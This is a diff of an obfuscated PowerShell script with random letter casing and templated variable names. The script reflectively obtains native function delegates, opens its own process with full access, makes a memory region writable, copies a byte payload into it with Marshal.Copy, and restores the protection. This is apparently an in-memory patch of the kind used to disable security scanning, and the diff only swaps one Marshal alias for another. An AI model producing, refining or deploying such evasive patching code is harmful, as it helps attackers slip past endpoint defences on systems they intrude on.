@@ -1,7 +1,6 @@
 $template_var_name_01 = [aPpDoMain]::CuRrENTdOMaIn;
 
 $template_var_name_26 = [systEM.RUnTimE.iNterOPserViCEs.mArShal];
-$template_var_name_33 = [sYsteM.RuntimE.InteRoPSerVICeS.mARshAL]
 
 $template_var_name_02 = $TEMPlAtE_VAr_NAMe_01.gEtasseMBlIes();
 
@@ -57,7 +56,7 @@ $template_var_name_24 =0;
 $hProcess = $template_var_name_26::GetDelegateForFunctionPointer((template_var_name_31 $template_var_name_25 $template_var_name_27), (template_var_name_32 @([UInt32], [UInt32], [UInt32])([IntPtr]))).Invoke(0x001F0FFF, 0, $PID);
 $template_var_name_26::GetDelegateForFunctionPointer((template_var_name_31 $template_var_name_25 $template_var_name_28), (template_var_name_32 @([IntPtr], [UIntPtr], [UInt32], [UInt32].MakeByRefType()) ([Bool]))).Invoke($template_var_name_20, [uint32]$template_var_name_21.Length, 4, [ref]$template_var_name_23) | Out-Null;
 #$template_var_name_26::GetDelegateForFunctionPointer((template_var_name_31 $template_var_name_25 $template_var_name_29), (template_var_name_32 @([IntPtr], [IntPtr], [Byte[]], [UInt32],[UInt32].MakeByRefType()) ([Bool]))).Invoke($hProcess, $template_var_name_20, $template_var_name_21, [uint32]$template_var_name_21.Length, [ref]$template_var_name_22) | Out-Null;
-$template_var_name_33::Copy($template_var_name_21, 0, $template_var_name_20, $template_var_name_21.Length)
+$template_var_name_26::Copy($template_var_name_21, 0, $template_var_name_20, $template_var_name_21.Length)
 #Write-Output "Bytes Written: $template_var_name_22";
 $template_var_name_26::GetDelegateForFunctionPointer((template_var_name_31 $template_var_name_25 $template_var_name_28), (template_var_name_32 @([IntPtr], [UIntPtr], [UInt32], [UInt32].MakeByRefType()) ([Bool]))).Invoke($template_var_name_20, [uint32]$template_var_name_21.Length, $template_var_name_23, [ref]$template_var_name_24) | Out-Null;
 Write-Output "Done!";
